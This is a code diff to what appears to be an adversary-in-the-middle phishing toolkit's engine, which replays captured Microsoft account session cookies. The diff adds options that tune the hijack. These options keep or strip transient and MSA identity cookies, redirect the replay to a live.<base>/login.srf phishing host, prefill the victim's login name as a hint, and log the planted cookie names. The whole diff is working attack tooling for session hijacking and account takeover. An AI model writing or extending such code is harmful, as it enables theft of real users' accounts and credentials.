@@ -882,7 +882,7 @@ class Engine extends EventEmitter {
   // Prepare everything a replay needs (cookies re-scoped to the current apex,
   // stale/cascade/MSA leftovers stripped, OIDC markers ensured, target resolved).
   // Shared by the browser-tab live link and the isolated session browser.
-  buildLiveContext(id) {
+  buildLiveContext(id, { drop = '' } = {}) {
     const session = this.db.getSession(id);
     if (!session) throw new Error(`unknown session: ${id}`);
     let latest = this.db.latestCookies(id);
@@ -892,8 +892,7 @@ class Engine extends EventEmitter {
         if (src) latest = this.db.latestCookies(src);
       } catch (err) { /* no source */ }
     }
-    if (!latest) throw new Error('session has no cookie snapshot yet');
-    // Re-scope the captured jar to the CURRENT apex. A session captured under an
+    if (!latest) throw new Error('session has no cookie snapshot yet');    // Re-scope the captured jar to the CURRENT apex. A session captured under an
     // earlier base domain (the operator changed it) still carries that domain on
     // every cookie, and planting `Domain=<old>` onto `<new>` hosts means the
     // browser drops them and the live browser lands logged out. `__Host-` must
@@ -944,7 +943,16 @@ class Engine extends EventEmitter {
       // into the (broken) account picker, dropping them lands on the password
       // page, which always works.
       const transient = /^(NAP|ANON|MSPAuth|MSPProf|MSPPre|MSPRequ|MSPOK|fpc|x-ms-gateway-slice|stsservicecookie)$|^esctx/;
-      for (let i = cookies.length - 1; i >= 0; i--) if (transient.test(cookies[i].name)) cookies.splice(i, 1);
+      if (!drop.split(',').includes('keepctx')) {
+        for (let i = cookies.length - 1; i >= 0; i--) if (transient.test(cookies[i].name)) cookies.splice(i, 1);
+      }
+      // Diagnostic: the MSA identity set makes AAD render the password view for a
+      // known account, but the context it mints then fails on the POST. Dropping
+      // it degrades the replay to a plain sign-in (identifier typed by hand).
+      if (drop.split(',').includes('identity')) {
+        const ident = /^__Host-MSAAUTHP?$|^(MSPCID|MUID|PPLState|JSHP?|WLSSC|SDIDC|MSCC|OParams1?|UC|ClientId)$/;
+        for (let i = cookies.length - 1; i >= 0; i--) if (ident.test(cookies[i].name)) cookies.splice(i, 1);
+      }
       // A stale MSA session still makes AAD render the account picker (whose POST
       // is what fails), so past STALE_MS drop the session too: AAD then serves the
       // identifier page and the operator finishes with the emailed code instead of
@@ -984,6 +992,7 @@ class Engine extends EventEmitter {
     // bootstrap re-auths in a loop, while an app happy with the SSO cookie
     // settles at once.
     let target = this.liveTarget(session.phishlet) || { host: primary, path: '/' };
+    console.log('[realm] ' + String(id).slice(0, 8) + ' ' + session.phishlet + ' consumer=' + consumerRealm + ' planted=' + cookies.map((c) => c.name).join(','));
     if (consumerRealm) {
       // A consumer jar goes to the sign-in landing, not the app: the app's own
       // authorize (scope=outlook…/.default) makes MSA answer with the account
@@ -993,8 +1002,22 @@ class Engine extends EventEmitter {
       const compiled = (this.proxy && this.proxy.phishlets || []).find((p) => p.name === session.phishlet);
       const landing = compiled && compiled.hosts && compiled.hosts[0] && compiled.hosts[0].landing;
       if (landing) target = { host: primary, path: landing };
+      // Diagnostic: start on the MSA-native front (`live.<base>/login.srf`) instead
+      // of the AAD consumers authorize, so the context is minted where the
+      // password form is served.
+      if (drop.split(',').includes('live')) {
+        const lv = (compiled && compiled.hosts || []).find((h) => h.landing === '/login.srf');
+        const qs = landing && landing.includes('?') ? landing.slice(landing.indexOf('?')) : '';
+        if (lv && lv.phish_sub) target = { host: `${lv.phish_sub}.${this.baseDomain}`, path: lv.landing + qs };
+      }
     }
     let targetUrl = `https://${target.host}${port}${target.path}${target.path.includes('?') ? '&' : '?'}l=${lure}`;
+    // Diagnostic: start from the identifier with the account prefilled instead of
+    // letting the planted session compose straight to the password view.
+    if (drop.split(',').includes('hint')) {
+      const who = this.loginName(id);
+      if (who) targetUrl += '&login_hint=' + encodeURIComponent(who);
+    }
     // Bind the replay browser to THIS session. The URL injector does this for
     // pasted links, but the isolated browser plants the jar directly and used to
     // arrive without a sid - so every replay opened a brand-new creds-less row
@@ -1018,8 +1041,8 @@ class Engine extends EventEmitter {
   // specific browser container, so the jar lands in that container instead of the
   // default one. Those links also get a longer window - switching windows and
   // pasting takes far longer than a click-through open.
-  async openLiveSession(id, { open = true, ttlMs } = {}) {
-    const { session, cookies, target, targetUrl, cookieCount, consumer } = this.buildLiveContext(id);
+  async openLiveSession(id, { open = true, ttlMs, drop = '' } = {}) {
+    const { session, cookies, target, targetUrl, cookieCount, consumer } = this.buildLiveContext(id, { drop });
     const token = this.live.register({
       cookies,
       targetUrl,
